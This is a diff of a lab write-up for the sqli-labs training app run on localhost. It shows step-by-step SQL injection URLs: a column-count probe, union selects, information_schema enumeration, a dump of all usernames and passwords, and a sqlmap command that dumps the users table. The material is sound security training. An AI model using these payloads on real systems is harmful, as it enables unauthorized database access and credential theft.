@@ -66,30 +66,50 @@ php -S 127.0.0.1:8090 -t .
 ### Deliverable 1. Display the Login name and password for arbitrary user
 * Open chrome, enter the following in search bar
 ```
-127.0.0.1:8090/sqli-labs-php7/Less-1/?id=1
+127.0.0.1:8090/Less-1/?id=1
 ``` 
+<img width="1194" alt="Deliverable 1" src="https://user-images.githubusercontent.com/60114072/201424999-59c37dd6-0217-494d-abb9-0f4393b8c4fe.png">
+
 ### Deliverable 2. Error condition when number of columns are exceeded
 * Open chrome, enter the following in search bar
 ```
-127.0.0.1:8090/sqli-labs-php7/Less-1/?id=1' order by 4%20--+
+127.0.0.1:8090/Less-1/?id=1' order by 4%20--+
 ```
+<img width="1350" alt="Deliverable 2 - Fatal Error" src="https://user-images.githubusercontent.com/60114072/201425032-0cbfe4eb-0a72-4717-88fa-9ac63d47cd7e.png">
+
 ### Deliverable 3. A Union select that displays your own value for login name and password
 * Open chrome, enter the following in search bar
 ```
-127.0.0.1:8090/sqli-labs-php7/Less-1/?id=-1' union select 1,user(),database()%20--+
+127.0.0.1:8090/Less-1/?id=-1' union select 1,user(),database()%20--+
 ``` 
+<img width="1190" alt="Deliverable 3" src="https://user-images.githubusercontent.com/60114072/201425054-8ca2c711-e6dd-46bb-82d2-cad1d7be1a04.png">
+
 ### Deliverable 4. Another union that displays the mysql user and database
 * Open chrome, enter the following in search bar
 ```
-127.0.0.1:8090/sqli-labs-php7/Less-1/?id=-1' union select 1,group_concat(table_name),3 from information_schema.tables where table_schema=database()--+
+127.0.0.1:8090/Less-1/?id=-1' union select 1,group_concat(table_name),3 from information_schema.tables where table_schema=database()--+
 ```
+<img width="1196" alt="Deliverable 4" src="https://user-images.githubusercontent.com/60114072/201425137-c3f01916-dc99-4531-87e9-3637622a371c.png">
+
 ### Deliverable 5. A union that dumps all the tables in the current database
 * Open chrome, enter the following in search bar
 ```
-127.0.0.1:8090/sqli-labs-php7/Less-1/?id=-1' union select 1,group_concat(column_name),3 from information_schema.columns where table_schema=database()--+
+127.0.0.1:8090/Less-1/?id=-1' union select 1,group_concat(column_name),3 from information_schema.columns where table_schema=database()--+
 ``` 
+<img width="1291" alt="Deliverable 5" src="https://user-images.githubusercontent.com/60114072/201425161-e1283e9e-cd00-4407-8703-110002a451dc.png">
+
 ### Deliverable 6. A union that dumps all the usernames and passwords
 * Open chrome, enter the following in search bar
 ```
-127.0.0.1:8090/sqli-labs-php7/Less-1/?id=-1' union select 1,group_concat(username),group_concat(password) from users --+
+127.0.0.1:8090/Less-1/?id=-1' union select 1,group_concat(username),group_concat(password) from users --+
+```
+<img width="1440" alt="Deliverable 6" src="https://user-images.githubusercontent.com/60114072/201425179-ac11e0cf-3cfb-4688-bd27-77741bb7d1c3.png">
+
+### Deliverable 7.  Figure out how to run sqlmap against the vulnerable uri:  http://127.0.0.1:8090/Less-1?id=1
+* Run this using Medium Difficulty and Intermediate Enumeration.
+* Figure out how to dump the contents of the users table in the security database.
+* Provide a screenshot showing the results of dumping the user's table.
+
+```
+sqlmap - u http://127.0.0.1:8090/Less-1/?id=1 -T users --level 2 --risk 2 --dump
 ```
